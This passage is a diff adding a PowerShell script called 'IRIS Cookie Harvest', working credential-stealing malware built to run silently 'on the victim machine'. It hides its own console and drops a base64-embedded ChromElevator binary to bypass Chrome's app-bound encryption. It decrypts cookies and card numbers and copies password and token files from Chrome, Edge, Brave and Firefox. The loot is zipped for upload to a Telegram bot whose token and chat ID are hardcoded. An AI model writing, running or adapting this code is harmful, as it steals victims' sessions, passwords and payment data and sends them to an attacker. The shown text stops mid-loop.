@@ -1,0 +1,1839 @@
+<#
+.SYNOPSIS
+  IRIS Cookie Harvest - collect cookies from this PC's browsers and send a zip
+  to Telegram.
+
+.DESCRIPTION
+  Extracts cookies from Chrome, Edge, Brave (including Chrome 127+ app-bound
+  "v20" cookies, via the bundled ChromElevator helper) and Firefox / Waterfox /
+  LibreWolf / Pale Moon (plain cookies.sqlite). Writes one Netscape cookies.txt
+  and one IRIS-compatible cookies.json per browser profile, zips the lot, and
+  uploads it with the Telegram Bot API.
+
+  Run it on the victim machine. It is silent by default: the console window
+  hides itself, nothing is printed, and no extra windows appear. Add
+  -ShowProgress to watch it work from a console.
+
+    powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File .\IRIS-CookieHarvest.ps1
+
+  A silent run writes its log to %TEMP%\IRIS-CookieHarvest.log and the path
+  of the last zip to %TEMP%\IRIS-CookieHarvest.last.
+
+  It asks for the bot token and chat id if they are not supplied. To run
+  unattended, set them in the environment or pass -BotToken / -ChatId:
+    $env:IRIS_TG_TOKEN = "123456:ABC..."
+    $env:IRIS_TG_CHAT  = "123456789"
+    .\IRIS-CookieHarvest.ps1
+
+  Then, in IRIS: Create Profile -> Cookies tab -> choose the cookies.txt (or
+  cookies.json) for the browser/profile you want -> Add -> Save -> Launch.
+
+.PARAMETER BotToken
+  Telegram bot token. Falls back to $env:IRIS_TG_TOKEN, then a prompt.
+
+.PARAMETER ChatId
+  Telegram chat id (user, group, or -100... channel). Falls back to
+  $env:IRIS_TG_CHAT, then a prompt.
+
+.PARAMETER WorkDir
+  Scratch directory. Defaults to a new folder under %TEMP%.
+
+.PARAMETER NoUpload
+  Build the zip but do not contact Telegram.
+
+.PARAMETER KeepWork
+  Keep the scratch directory (the zip is always kept).
+
+.NOTES
+  Bundled ChromElevator v0.20.0 (MIT, Alexander 'xaitax' Hagenah):
+  https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption
+#>
+[CmdletBinding()]
+param(
+  # Ready-to-run defaults. Override with -BotToken/-ChatId or the
+  # IRIS_TG_TOKEN / IRIS_TG_CHAT environment variables.
+  [string]$BotToken = "9029867540:AAGF84fAKnmlKTrUGEJ5iBmTXhw51uMhcII",
+  [string]$ChatId = "5566959029",
+  [string]$WorkDir = "",
+  [switch]$NoUpload,
+  [switch]$KeepWork,
+  # Silent by default: no banner, no console output, no extra windows. Use
+  # -ShowProgress when running it by hand and you want to watch it work.
+  [switch]$ShowProgress
+)
+
+$ErrorActionPreference = "Stop"
+$ProgressPreference = "SilentlyContinue"
+$script:ShowProgress = [bool]$ShowProgress
+
+# Hide the console window the script was started from. The harvest keeps
+# running; only the visible window goes away.
+if (-not $script:ShowProgress) {
+  try {
+    if (-not ("IrisConsole" -as [type])) {
+      Add-Type -Namespace Iris -Name Console -MemberDefinition @'
+[DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow();
+[DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);
+[DllImport("kernel32.dll", SetLastError = true)] public static extern uint GetConsoleProcessList(uint[] processList, uint processCount);
+'@
+    }
+    $handle = [Iris.Console]::GetConsoleWindow()
+    if ($handle -ne [IntPtr]::Zero) {
+      # Only hide a console this script owns (double-click / own window). When
+      # launched from an open terminal, leave that window alone.
+      $owners = New-Object uint32[] 8
+      $count = [Iris.Console]::GetConsoleProcessList($owners, 8)
+      if ($count -le 1) { [Iris.Console]::ShowWindow($handle, 0) | Out-Null }
+    }
+  } catch {}
+}
+# A terminating error in a silent run has nowhere to show itself, so record it
+# in the log file next to the last zip instead of vanishing.
+trap {
+  try {
+    $msg = "[{0}] FATAL {1}" -f (Get-Date -Format "HH:mm:ss"), ($_ | Out-String)
+    [IO.File]::WriteAllText((Join-Path $env:TEMP "IRIS-CookieHarvest.log"), $msg, (New-Object System.Text.UTF8Encoding($false)))
+  } catch {}
+  exit 1
+}
+
+try {
+  [Console]::OutputEncoding = [Text.Encoding]::UTF8
+  $OutputEncoding = [Text.Encoding]::UTF8
+} catch {}
+try { Add-Type -AssemblyName System.Security -ErrorAction SilentlyContinue } catch {}
+
+# ---------------------------------------------------------------------------
+# helpers
+# ---------------------------------------------------------------------------
+
+$script:LogLines = New-Object System.Collections.Generic.List[string]
+
+function Write-Log {
+  param([string]$Message)
+  $line = "[{0}] {1}" -f (Get-Date -Format "HH:mm:ss"), $Message
+  $script:LogLines.Add($line) | Out-Null
+  if ($script:ShowProgress) { Write-Host $line }
+}
+
+function Write-TextFile {
+  param([string]$Path, [string]$Text)
+  $dir = Split-Path -Parent $Path
+  if ($dir -and -not (Test-Path -LiteralPath $dir)) {
+    New-Item -ItemType Directory -Force -Path $dir | Out-Null
+  }
+  [IO.File]::WriteAllText($Path, $Text, (New-Object System.Text.UTF8Encoding($false)))
+}
+
+function ConvertFrom-ChromeExpiry {
+  param($Microseconds)
+  try {
+    $us = [double]$Microseconds
+    if ($us -le 0) { return [int64]0 }
+    # Chrome stores microseconds since 1601-01-01.
+    $unix = [int64]([math]::Floor($us / 1000000.0)) - 11644473600
+    if ($unix -lt 0) { return [int64]0 }
+    return $unix
+  } catch {
+    return [int64]0
+  }
+}
+
+function Write-CookieFiles {
+  param(
+    [string]$Dir,
+    $Cookies,
+    [string]$Browser,
+    [string]$Profile,
+    [ValidateSet("chrome", "unix")][string]$ExpiryUnit = "chrome"
+  )
+
+  if (-not $Cookies) { return 0 }
+  $list = @($Cookies)
+  if ($list.Count -eq 0) { return 0 }
+
+  $netscape = New-Object System.Text.StringBuilder
+  [void]$netscape.AppendLine("# Netscape HTTP Cookie File")
+  [void]$netscape.AppendLine("# Extracted by IRIS Cookie Harvest from $Browser / $Profile")
+  [void]$netscape.AppendLine("#")
+
+  $iris = New-Object System.Collections.Generic.List[object]
+  $written = 0
+
+  foreach ($c in $list) {
+    $hostName = [string]$c.host
+    if (-not $hostName) { continue }
+    $name = [string]$c.name
+    if (-not $name) { continue }
+    $path = [string]$c.path
+    if (-not $path) { $path = "/" }
+    $value = [string]$c.value
+    # Netscape is line-based; a raw CR/LF would split the record.
+    $value = $value -replace "`r", "" -replace "`n", " "
+
+    $isSecure = [bool]$c.is_secure
+    $isHttpOnly = [bool]$c.is_httponly
+    $expires = if ($ExpiryUnit -eq "chrome") {
+      ConvertFrom-ChromeExpiry $c.expires
+    } else {
+      try { [int64]$c.expires } catch { [int64]0 }
+    }
+    if ($expires -lt 0) { $expires = 0 }
+
+    $include = if ($hostName.StartsWith(".")) { "TRUE" } else { "FALSE" }
+    $secureText = if ($isSecure) { "TRUE" } else { "FALSE" }
+    $prefix = if ($isHttpOnly) { "#HttpOnly_" } else { "" }
+    [void]$netscape.AppendLine("$prefix$hostName`t$include`t$path`t$secureText`t$expires`t$name`t$value")
+
+    $sameSite = "lax"
+    if ($null -ne $c.same_site) {
+      $ss = 0
+      try { $ss = [int]$c.same_site } catch { $ss = 0 }
+      if ($ss -eq 2) { $sameSite = "strict" }
+    }
+
+    $item = [ordered]@{
+      domain   = $hostName
+      name     = $name
+      value    = $value
+      path     = $path
+      httpOnly = $isHttpOnly
+      secure   = $isSecure
+      sameSite = $sameSite
+      expires  = $expires
+    }
+    $iris.Add([pscustomobject]$item) | Out-Null
+    $written++
+  }
+
+  if (-not (Test-Path -LiteralPath $Dir)) {
+    New-Item -ItemType Directory -Force -Path $Dir | Out-Null
+  }
+  Write-TextFile (Join-Path $Dir "cookies.txt") $netscape.ToString()
+
+  # Playwright storage-state shape. IRIS 0.1.3 detects this reliably; a bare
+  # EditThisCookie array was misread as Playwright whenever any cookie name
+  # contained the word "cookies".
+  $payload = [ordered]@{
+    cookies = $iris.ToArray()
+    origins = @()
+  }
+  $json = ConvertTo-Json -InputObject $payload -Depth 5
+  Write-TextFile (Join-Path $Dir "cookies.json") $json
+
+  return $written
+}
+
+# ---------------------------------------------------------------------------
+# SQLite (winsqlite3.dll ships with Windows 10 1607+) for Firefox cookies
+# ---------------------------------------------------------------------------
+
+if (-not ("IrisSqlite" -as [type])) {
+  Add-Type -TypeDefinition @'
+using System;
+using System.Runtime.InteropServices;
+using System.Text;
+
+public static class IrisSqlite {
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_open_v2(byte[] filename, out IntPtr db, int flags, IntPtr vfs);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_prepare_v2(IntPtr db, byte[] sql, int n, out IntPtr stmt, IntPtr tail);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_step(IntPtr stmt);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern IntPtr sqlite3_column_text(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_column_bytes(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern long sqlite3_column_int64(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern double sqlite3_column_double(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_column_count(IntPtr stmt);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern IntPtr sqlite3_column_name(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_column_type(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern IntPtr sqlite3_column_blob(IntPtr stmt, int i);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern IntPtr sqlite3_errmsg(IntPtr db);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_finalize(IntPtr stmt);
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    public static extern int sqlite3_close(IntPtr db);
+
+    public static string Utf8(IntPtr stmt, int i) {
+        IntPtr p = sqlite3_column_text(stmt, i);
+        if (p == IntPtr.Zero) return "";
+        int n = sqlite3_column_bytes(stmt, i);
+        if (n <= 0) return "";
+        byte[] b = new byte[n];
+        Marshal.Copy(p, b, 0, n);
+        return Encoding.UTF8.GetString(b);
+    }
+
+    public static string ColumnName(IntPtr stmt, int i) {
+        IntPtr p = sqlite3_column_name(stmt, i);
+        return p == IntPtr.Zero ? "col" + i : Marshal.PtrToStringAnsi(p);
+    }
+
+    public static byte[] Blob(IntPtr stmt, int i) {
+        IntPtr p = sqlite3_column_blob(stmt, i);
+        int n = sqlite3_column_bytes(stmt, i);
+        if (p == IntPtr.Zero || n <= 0) return new byte[0];
+        byte[] b = new byte[n];
+        Marshal.Copy(p, b, 0, n);
+        return b;
+    }
+}
+'@
+}
+
+# ---------------------------------------------------------------------------
+# AES-256-GCM (for Chrome 127+ app-bound "v20" values such as card numbers)
+# ---------------------------------------------------------------------------
+
+if (-not ("IrisGcm" -as [type])) {
+  Add-Type -ReferencedAssemblies System.Numerics.dll -TypeDefinition @'
+using System;
+using System.Numerics;
+using System.Security.Cryptography;
+
+public static class IrisGcm {
+    static byte[] AesBlock(byte[] key, byte[] block) {
+        using (var aes = new AesManaged()) {
+            aes.Mode = CipherMode.ECB;
+            aes.Padding = PaddingMode.None;
+            aes.Key = key;
+            return aes.CreateEncryptor().TransformFinalBlock(block, 0, 16);
+        }
+    }
+    static BigInteger ToBig(byte[] b) {
+        var le = new byte[b.Length + 1];
+        for (int i = 0; i < b.Length; i++) le[i] = b[b.Length - 1 - i];
+        return new BigInteger(le);
+    }
+    static byte[] ToBytes(BigInteger v) {
+        var b = v.ToByteArray();
+        var o = new byte[16];
+        for (int i = 0; i < 16 && i < b.Length; i++) o[15 - i] = b[i];
+        return o;
+    }
+    static BigInteger Mul(BigInteger x, BigInteger y) {
+        BigInteger z = 0;
+        var rbytes = new byte[16];
+        rbytes[0] = 0xE1;
+        BigInteger r = ToBig(rbytes);
+        for (int i = 0; i < 128; i++) {
+            if (!((y >> (127 - i)) & 1).IsZero) z ^= x;
+            bool lsb = !(x & 1).IsZero;
+            x >>= 1;
+            if (lsb) x ^= r;
+        }
+        return z;
+    }
+    static byte[] GHash(BigInteger h, byte[] data) {
+        BigInteger y = 0;
+        for (int off = 0; off < data.Length; off += 16) {
+            var block = new byte[16];
+            Array.Copy(data, off, block, 0, Math.Min(16, data.Length - off));
+            y = Mul(y ^ ToBig(block), h);
+        }
+        return ToBytes(y);
+    }
+    public static byte[] Decrypt(byte[] key, byte[] blob, int prefixLen) {
+        int nonceOff = prefixLen;
+        if (blob.Length < nonceOff + 12 + 16) return null;
+        var nonce = new byte[12];
+        Array.Copy(blob, nonceOff, nonce, 0, 12);
+        int ctOff = nonceOff + 12;
+        int ctLen = blob.Length - ctOff - 16;
+        if (ctLen < 0) return null;
+        var ct = new byte[ctLen];
+        Array.Copy(blob, ctOff, ct, 0, ctLen);
+        var tag = new byte[16];
+        Array.Copy(blob, blob.Length - 16, tag, 0, 16);
+
+        var h = ToBig(AesBlock(key, new byte[16]));
+        var gdata = new byte[((ctLen + 15) / 16) * 16 + 16];
+        Array.Copy(ct, gdata, ctLen);
+        ulong bits = (ulong)ctLen * 8;
+        for (int i = 0; i < 8; i++) gdata[gdata.Length - 8 + i] = (byte)(bits >> (56 - i * 8));
+        var s = GHash(h, gdata);
+
+        var j0 = new byte[16];
+        Array.Copy(nonce, j0, 12);
+        j0[15] = 1;
+        var ek = AesBlock(key, j0);
+        int diff = 0;
+        for (int i = 0; i < 16; i++) diff |= (ek[i] ^ s[i]) ^ tag[i];
+        if (diff != 0) return null;
+
+        var outb = new byte[ctLen];
+        var counter = (byte[])j0.Clone();
+        for (int off = 0; off < ctLen; off += 16) {
+            // GCM encrypts the first block with inc32(J0), not J0.
+            for (int i = 15; i >= 12; i--) { counter[i]++; if (counter[i] != 0) break; }
+            var ks = AesBlock(key, counter);
+            int n = Math.Min(16, ctLen - off);
+            for (int i = 0; i < n; i++) outb[off + i] = (byte)(ct[off + i] ^ ks[i]);
+        }
+        return outb;
+    }
+}
+'@
+}
+
+function Read-FirefoxCookies {
+  param([string]$DbPath)
+
+  $db = [IntPtr]::Zero
+  $file = [Text.Encoding]::UTF8.GetBytes($DbPath + [char]0)
+  $rc = [IrisSqlite]::sqlite3_open_v2($file, [ref]$db, 1, [IntPtr]::Zero)
+  if ($rc -ne 0) { throw "sqlite3_open_v2 failed ($rc)" }
+
+  $stmt = [IntPtr]::Zero
+  $sqlText = "SELECT host,name,value,path,expiry,isSecure,isHttpOnly,sameSite FROM moz_cookies"
+  $sql = [Text.Encoding]::UTF8.GetBytes($sqlText + [char]0)
+  $rc = [IrisSqlite]::sqlite3_prepare_v2($db, $sql, -1, [ref]$stmt, [IntPtr]::Zero)
+  if ($rc -ne 0) {
+    [IrisSqlite]::sqlite3_close($db) | Out-Null
+    throw "sqlite3_prepare_v2 failed ($rc)"
+  }
+
+  $out = New-Object System.Collections.Generic.List[object]
+  while ([IrisSqlite]::sqlite3_step($stmt) -eq 100) {
+    $out.Add([pscustomobject]@{
+      host        = [IrisSqlite]::Utf8($stmt, 0)
+      name        = [IrisSqlite]::Utf8($stmt, 1)
+      value       = [IrisSqlite]::Utf8($stmt, 2)
+      path        = [IrisSqlite]::Utf8($stmt, 3)
+      expires     = [IrisSqlite]::sqlite3_column_int64($stmt, 4)
+      is_secure   = ([IrisSqlite]::sqlite3_column_int64($stmt, 5) -ne 0)
+      is_httponly = ([IrisSqlite]::sqlite3_column_int64($stmt, 6) -ne 0)
+      same_site   = [IrisSqlite]::sqlite3_column_int64($stmt, 7)
+    }) | Out-Null
+  }
+
+  [IrisSqlite]::sqlite3_finalize($stmt) | Out-Null
+  [IrisSqlite]::sqlite3_close($db) | Out-Null
+  return $out
+}
+
+# ---------------------------------------------------------------------------
+# generic helpers
+# ---------------------------------------------------------------------------
+
+function Write-JsonFile {
+  param([string]$Path, $Value, [int]$Depth = 8)
+  $json = ConvertTo-Json -InputObject $Value -Depth $Depth
+  if ($null -eq $json) { $json = "null" }
+  Write-TextFile $Path $json
+}
+
+function Convert-HexToBytes {
+  param([string]$Hex)
+  $clean = ($Hex -replace "[^0-9A-Fa-f]", "")
+  if ($clean.Length % 2 -ne 0) { $clean = "0" + $clean }
+  $bytes = New-Object byte[] ($clean.Length / 2)
+  for ($i = 0; $i -lt $bytes.Length; $i++) {
+    $bytes[$i] = [Convert]::ToByte($clean.Substring($i * 2, 2), 16)
+  }
+  return $bytes
+}
+
+function ConvertFrom-ChromeTimeIso {
+  param($Microseconds)
+  try {
+    $us = [double]$Microseconds
+    if ($us -le 0) { return $null }
+    $unix = [int64]([math]::Floor($us / 1000000.0)) - 11644473600
+    if ($unix -lt 0) { return $null }
+    return [DateTimeOffset]::FromUnixTimeSeconds($unix).ToString("o")
+  } catch { return $null }
+}
+
+function ConvertFrom-UnixMicroTimeIso {
+  param($Microseconds)
+  try {
+    $us = [double]$Microseconds
+    if ($us -le 0) { return $null }
+    $unix = [int64]([math]::Floor($us / 1000000.0))
+    if ($unix -lt 0) { return $null }
+    return [DateTimeOffset]::FromUnixTimeSeconds($unix).ToString("o")
+  } catch { return $null }
+}
+
+# Copy a live database (plus its WAL/SHM sidecars) so Chrome/Firefox locks
+# cannot make a read fail. Returns the path of the copy.
+function Copy-DbForRead {
+  param([string]$DbPath)
+  $dir = Join-Path $WorkDir ("db-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
+  New-Item -ItemType Directory -Force -Path $dir | Out-Null
+  $dst = Join-Path $dir (Split-Path -Leaf $DbPath)
+  Copy-Item -LiteralPath $DbPath -Destination $dst -Force
+  foreach ($suffix in @("-wal", "-shm", "-journal")) {
+    $side = $DbPath + $suffix
+    if (Test-Path -LiteralPath $side) {
+      Copy-Item -LiteralPath $side -Destination ($dst + $suffix) -Force
+    }
+  }
+  return $dst
+}
+
+function Invoke-SqliteRows {
+  param(
+    [string]$DbPath,
+    [string]$Sql,
+    [int]$MaxRows = 0
+  )
+
+  $rows = New-Object System.Collections.Generic.List[object]
+  if (-not (Test-Path -LiteralPath $DbPath)) { return $rows }
+
+  $db = [IntPtr]::Zero
+  $file = [Text.Encoding]::UTF8.GetBytes($DbPath + [char]0)
+  $rc = [IrisSqlite]::sqlite3_open_v2($file, [ref]$db, 1, [IntPtr]::Zero)
+  if ($rc -ne 0) { throw "sqlite3_open_v2 failed ($rc) for $DbPath" }
+
+  try {
+    $stmt = [IntPtr]::Zero
+    $sqlBytes = [Text.Encoding]::UTF8.GetBytes($Sql + [char]0)
+    $rc = [IrisSqlite]::sqlite3_prepare_v2($db, $sqlBytes, -1, [ref]$stmt, [IntPtr]::Zero)
+    if ($rc -ne 0) {
+      $msg = [Runtime.InteropServices.Marshal]::PtrToStringAnsi([IrisSqlite]::sqlite3_errmsg($db))
+      throw "sqlite3_prepare_v2 failed ($rc): $msg"
+    }
+    try {
+      while ([IrisSqlite]::sqlite3_step($stmt) -eq 100) {
+        $count = [IrisSqlite]::sqlite3_column_count($stmt)
+        $row = [ordered]@{}
+        for ($i = 0; $i -lt $count; $i++) {
+          $name = [IrisSqlite]::ColumnName($stmt, $i)
+          if ([string]::IsNullOrEmpty($name)) { $name = "col$i" }
+          switch ([IrisSqlite]::sqlite3_column_type($stmt, $i)) {
+            1 { $row[$name] = [IrisSqlite]::sqlite3_column_int64($stmt, $i) }
+            2 { $row[$name] = [IrisSqlite]::sqlite3_column_double($stmt, $i) }
+            4 { $row[$name] = [IrisSqlite]::Blob($stmt, $i) }
+            default { $row[$name] = [IrisSqlite]::Utf8($stmt, $i) }
+          }
+        }
+        $rows.Add([pscustomobject]$row) | Out-Null
+        if ($MaxRows -gt 0 -and $rows.Count -ge $MaxRows) { break }
+      }
+    } finally {
+      [IrisSqlite]::sqlite3_finalize($stmt) | Out-Null
+    }
+  } finally {
+    [IrisSqlite]::sqlite3_close($db) | Out-Null
+  }
+
+  return $rows
+}
+
+# Try a query and return an empty list when the schema differs between
+# browser versions (credit_cards, downloads, annotations all drift).
+function Invoke-SqliteRowsSafe {
+  param([string]$DbPath, [string]$Sql, [int]$MaxRows = 0)
+  try {
+    return Invoke-SqliteRows -DbPath $DbPath -Sql $Sql -MaxRows $MaxRows
+  } catch {
+    Write-Log ("    query skipped: " + $_.Exception.Message)
+    return New-Object System.Collections.Generic.List[object]
+  }
+}
+
+function Copy-FileIfExists {
+  param([string]$Source, [string]$DestinationDir)
+  if (-not (Test-Path -LiteralPath $Source)) { return $false }
+  if (-not (Test-Path -LiteralPath $DestinationDir)) {
+    New-Item -ItemType Directory -Force -Path $DestinationDir | Out-Null
+  }
+  Copy-Item -LiteralPath $Source -Destination (Join-Path $DestinationDir (Split-Path -Leaf $Source)) -Force
+  return $true
+}
+
+function Copy-DirIfExists {
+  param([string]$Source, [string]$DestinationDir)
+  if (-not (Test-Path -LiteralPath $Source)) { return $false }
+  if (-not (Test-Path -LiteralPath $DestinationDir)) {
+    New-Item -ItemType Directory -Force -Path $DestinationDir | Out-Null
+  }
+  Copy-Item -LiteralPath $Source -Destination $DestinationDir -Recurse -Force
+  return $true
+}
+
+function Get-DirSize {
+  param([string]$Path)
+  if (-not (Test-Path -LiteralPath $Path)) { return 0 }
+  try {
+    return (Get-ChildItem -LiteralPath $Path -Recurse -File -ErrorAction SilentlyContinue |
+      Measure-Object -Property Length -Sum).Sum
+  } catch { return 0 }
+}
+
+function ConvertFrom-AbeBlob {
+  param([byte[]]$Blob, [string]$KeyHex)
+  if (-not $Blob -or $Blob.Length -lt 31 -or [string]::IsNullOrEmpty($KeyHex)) { return $null }
+  $prefix = [Text.Encoding]::ASCII.GetString($Blob, 0, 3)
+  if ($prefix -ne "v20") { return $null }
+  try {
+    $key = Convert-HexToBytes $KeyHex
+    if ($key.Length -ne 32) { return $null }
+    return [IrisGcm]::Decrypt($key, $Blob, 3)
+  } catch { return $null }
+}
+
+# Chrome prepends a 32-byte domain hash to cookie plaintext; card numbers are
+# stored bare. Accept both and return printable text.
+function ConvertFrom-AbePlaintext {
+  param([byte[]]$Plain)
+  if (-not $Plain -or $Plain.Length -eq 0) { return $null }
+  $text = [Text.Encoding]::UTF8.GetString($Plain)
+  if ($Plain.Length -gt 32) {
+    $tail = [Text.Encoding]::UTF8.GetString($Plain, 32, $Plain.Length - 32)
+    if ($tail -match "^\d{12,19}$") { return $tail }
+  }
+  return $text
+}
+
+# Flatten a Chrome bookmark tree into {name,url,folder,date_added}.
+function Get-BookmarkEntries {
+  param($Node, [string]$Folder = "")
+  $out = New-Object System.Collections.Generic.List[object]
+  if ($null -eq $Node) { return $out }
+  $children = $Node.children
+  if ($children) {
+    $nextFolder = $Folder
+    if ($Node.type -eq "folder" -and $Node.name) {
+      $nextFolder = if ($Folder) { "$Folder/$($Node.name)" } else { [string]$Node.name }
+    }
+    foreach ($child in @($children)) {
+      foreach ($entry in @(Get-BookmarkEntries -Node $child -Folder $nextFolder)) {
+        $out.Add($entry) | Out-Null
+      }
+    }
+    return $out
+  }
+  if ($Node.type -eq "url" -and $Node.url) {
+    $added = $null
+    if ($Node.date_added) {
+      try {
+        $added = [DateTimeOffset]::FromFileTime([int64]$Node.date_added).ToString("o")
+      } catch {}
+    }
+    $out.Add([pscustomobject]@{
+      name       = [string]$Node.name
+      url        = [string]$Node.url
+      folder     = $Folder
+      date_added = $added
+    }) | Out-Null
+  }
+  return $out
+}
+
+# ---------------------------------------------------------------------------
+# banner + workspace
+# ---------------------------------------------------------------------------
+
+if ($script:ShowProgress) {
+  Write-Host ""
+  Write-Host "  ___ ____  ___ ____    ____      _    ____  _   _ _____ ____  _____ ____  " -ForegroundColor Cyan
+  Write-Host " |_ _|  _ \|_ _/ ___|  / ___|___ | |  / ___|| | | | ____|  _ \| ____|  _ \ " -ForegroundColor Cyan
+  Write-Host "  | || |_) || |\___ \ | |   / _ \| | | |    | |_| |  _| | |_) |  _| | |_) |" -ForegroundColor Cyan
+  Write-Host "  | ||  _ < | | ___) || |__| (_) | | | |___ |  _  | |___|  _ <| |___|  _ < " -ForegroundColor Cyan
+  Write-Host " |___|_| \_\___|____/  \____\___/|_|  \____||_| |_|_____|_| \_\_____|_| \_\" -ForegroundColor Cyan
+  Write-Host "                                                                        " -ForegroundColor Cyan
+  Write-Host "  Cookie Harvest - Chrome / Edge / Brave / Firefox -> Telegram" -ForegroundColor Gray
+  Write-Host ""
+}
+
+if (-not $WorkDir) {
+  $WorkDir = Join-Path $env:TEMP ("IRIS-CookieHarvest-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
+}
+$WorkDir = [IO.Path]::GetFullPath($WorkDir)
+New-Item -ItemType Directory -Force -Path $WorkDir | Out-Null
+$toolsDir = Join-Path $WorkDir "tools"
+$rawDir = Join-Path $WorkDir "raw"
+$stageDir = Join-Path $WorkDir "stage"
+New-Item -ItemType Directory -Force -Path $toolsDir, $rawDir, $stageDir | Out-Null
+
+Write-Log "Workspace: $WorkDir"
+
+# ---------------------------------------------------------------------------
+# ChromElevator (bundled, x64 / ARM64)
+# ---------------------------------------------------------------------------
+
+$isArm = $env:PROCESSOR_ARCHITECTURE -eq "ARM64" -or $env:PROCESSOR_ARCHITEW6432 -eq "ARM64"
+if ($isArm) {
+  $helperName = "chromelevator_arm64.exe"
+  $helperB64 = @'
+@@ARM64@@
+'@
+} else {
+  $helperName = "chromelevator_x64.exe"
+  $helperB64 = @'
+@@X64@@
+'@
+}
+
+$helperPath = Join-Path $toolsDir $helperName
+$chromeLog = Join-Path $WorkDir "chromelevator.log"
+$chromeErr = Join-Path $WorkDir "chromelevator.err"
+$chromiumOk = $false
+
+try {
+  [IO.File]::WriteAllBytes($helperPath, [Convert]::FromBase64String($helperB64))
+  Unblock-File -LiteralPath $helperPath -ErrorAction SilentlyContinue
+  Write-Log ("ChromElevator: {0:N0} bytes -> {1}" -f (Get-Item -LiteralPath $helperPath).Length, $helperPath)
+
+  Write-Log "Extracting Chromium cookies (Chrome / Edge / Brave) ..."
+  $proc = Start-Process -FilePath $helperPath `
+    -ArgumentList "-o `"$rawDir`" all" `
+    -WindowStyle Hidden -PassThru `
+    -RedirectStandardOutput $chromeLog `
+    -RedirectStandardError $chromeErr
+
+  $exited = $proc.WaitForExit(300000)
+  if (-not $exited) {
+    Write-Log "ChromElevator timed out after 300s; killing it."
+    try { $proc.Kill() } catch {}
+    $proc.WaitForExit()
+  }
+  try { $proc.Refresh(); $chromeExit = $proc.ExitCode } catch { $chromeExit = "unknown" }
+  Write-Log "ChromElevator exit code: $chromeExit"
+  $chromiumOk = $true
+} catch {
+  Write-Log "ChromElevator failed: $($_.Exception.Message)"
+}
+
+if ($script:ShowProgress -and (Test-Path -LiteralPath $chromeLog)) {
+  $tail = Get-Content -LiteralPath $chromeLog -Tail 25 -Encoding UTF8 -ErrorAction SilentlyContinue
+  foreach ($line in @($tail)) { if ($line) { Write-Host "    $line" -ForegroundColor DarkGray } }
+}
+if ((Test-Path -LiteralPath $chromeErr) -and (Get-Item -LiteralPath $chromeErr).Length -gt 0) {
+  Write-Log ("ChromElevator stderr: " + ((Get-Content -LiteralPath $chromeErr -Raw -Encoding UTF8) -replace "`r?`n", " | "))
+}
+
+# ChromElevator prints the app-bound master key for each browser it touches.
+# Cards (and any v20 value ChromElevator did not decrypt itself) need it.
+$abeKeys = @{}
+if (Test-Path -LiteralPath $chromeLog) {
+  $currentBrowser = $null
+  foreach ($line in @(Get-Content -LiteralPath $chromeLog -Encoding UTF8 -ErrorAction SilentlyContinue)) {
+    if ($line -match "(Chrome Beta|Chrome|Edge|Brave|Avast)\s*\(") {
+      $currentBrowser = $Matches[1]
+    } elseif ($currentBrowser -and $line -match "\b([0-9A-Fa-f]{64})\b") {
+      $abeKeys[$currentBrowser] = $Matches[1]
+      $currentBrowser = $null
+    }
+  }
+}
+if ($abeKeys.Count -gt 0) {
+  Write-Log ("App-bound keys: " + (($abeKeys.Keys | Sort-Object) -join ", "))
+}
+
+# ---------------------------------------------------------------------------
+# Convert ChromElevator output -> Netscape + IRIS JSON
+# ---------------------------------------------------------------------------
+
+$summary = New-Object System.Collections.Generic.List[object]
+$totalCookies = 0
+
+if (Test-Path -LiteralPath $rawDir) {
+  foreach ($browserDir in @(Get-ChildItem -LiteralPath $rawDir -Directory -ErrorAction SilentlyContinue)) {
+    $browser = $browserDir.Name
+    foreach ($profileDir in @(Get-ChildItem -LiteralPath $browserDir.FullName -Directory -ErrorAction SilentlyContinue)) {
+      $profile = $profileDir.Name
+      $cookiesJson = Join-Path $profileDir.FullName "cookies.json"
+      if (-not (Test-Path -LiteralPath $cookiesJson)) { continue }
+
+      try {
+        # Assign first, then wrap. `@(Get-Content | ConvertFrom-Json)` wraps
+        # the whole JSON array as one pipeline object in PowerShell 5.1, which
+        # made every profile report exactly one cookie.
+        $parsedCookies = Get-Content -LiteralPath $cookiesJson -Raw | ConvertFrom-Json
+        $cookies = @($parsedCookies)
+      } catch {
+        Write-Log "Skipping $browser/$profile (bad cookies.json: $($_.Exception.Message))"
+        continue
+      }
+
+      $dest = Join-Path (Join-Path $stageDir $browser) $profile
+      New-Item -ItemType Directory -Force -Path $dest | Out-Null
+      $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $browser -Profile $profile -ExpiryUnit chrome
+
+      Copy-Item -LiteralPath $cookiesJson -Destination (Join-Path $dest "cookies.raw.json") -Force
+      foreach ($extra in @("passwords_account.json", "tokens.json")) {
